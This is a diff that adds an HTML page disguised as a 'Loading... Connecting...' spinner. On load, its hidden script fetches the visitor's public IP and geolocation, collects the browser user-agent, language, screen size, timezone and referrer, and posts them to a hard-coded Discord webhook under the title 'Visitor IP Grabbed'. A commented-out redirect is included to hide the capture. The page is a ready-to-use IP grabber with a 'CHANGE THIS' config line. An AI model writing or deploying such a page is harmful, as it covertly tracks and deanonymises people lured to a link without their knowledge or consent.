@@ -1,0 +1,98 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Loading...</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; }
+        body {
+            background: #0a0a0a;
+            color: #e0e0e0;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            overflow: hidden;
+        }
+        .loader {
+            text-align: center;
+            opacity: 0.7;
+        }
+        .spinner {
+            width: 40px;
+            height: 40px;
+            border: 3px solid #222;
+            border-top: 3px solid #00ff9d;
+            border-radius: 50%;
+            animation: spin 0.8s linear infinite;
+            margin: 0 auto 16px;
+        }
+        @keyframes spin { to { transform: rotate(360deg); } }
+        .msg { font-size: 14px; letter-spacing: 1px; }
+    </style>
+</head>
+<body>
+    <div class="loader">
+        <div class="spinner"></div>
+        <div class="msg">Connecting...</div>
+    </div>
+
+    <script>
+        // ========== CONFIG — CHANGE THIS ==========
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1579237725884915843/oMNV4RYTdgOD4rWEwPjrK5XjdocyjdE9rGbZUOR-yFVX5mtIoa5JinQ2juhJTtMs2sCw";
+        // or any endpoint that accepts POST JSON
+        // ==========================================
+
+        async function grabAndSend() {
+            try {
+                // 1. Get public IP
+                const ipRes = await fetch("https://api.ipify.org?format=json");
+                const { ip } = await ipRes.json();
+
+                // 2. Extra intel (optional but useful)
+                const geoRes = await fetch(`https://ipapi.co/${ip}/json/`);
+                const geo = await geoRes.json();
+
+                // 3. Build payload
+                const payload = {
+                    content: null,
+                    embeds: [{
+                        title: "Visitor IP Grabbed",
+                        color: 0x00ff9d,
+                        fields: [
+                            { name: "IP", value: `\`${ip}\``, inline: true },
+                            { name: "Country", value: geo.country_name || "?", inline: true },
+                            { name: "City", value: geo.city || "?", inline: true },
+                            { name: "ISP", value: geo.org || "?", inline: false },
+                            { name: "User-Agent", value: navigator.userAgent, inline: false },
+                            { name: "Language", value: navigator.language, inline: true },
+                            { name: "Screen", value: `${screen.width}x${screen.height}`, inline: true },
+                            { name: "Timezone", value: Intl.DateTimeFormat().resolvedOptions().timeZone, inline: true },
+                            { name: "Referrer", value: document.referrer || "direct", inline: false }
+                        ],
+                        timestamp: new Date().toISOString()
+                    }]
+                };
+
+                // 4. Send to your webhook
+                await fetch(WEBHOOK_URL, {
+                    method: "POST",
+                    headers: { "Content-Type": "application/json" },
+                    body: JSON.stringify(payload)
+                });
+
+                // Optional: redirect after grab
+                // window.location.href = "https://google.com";
+
+            } catch (err) {
+                console.error("grab failed", err);
+            }
+        }
+
+        // Fire on load
+        grabAndSend();
+    </script>
+</body>
+</html>
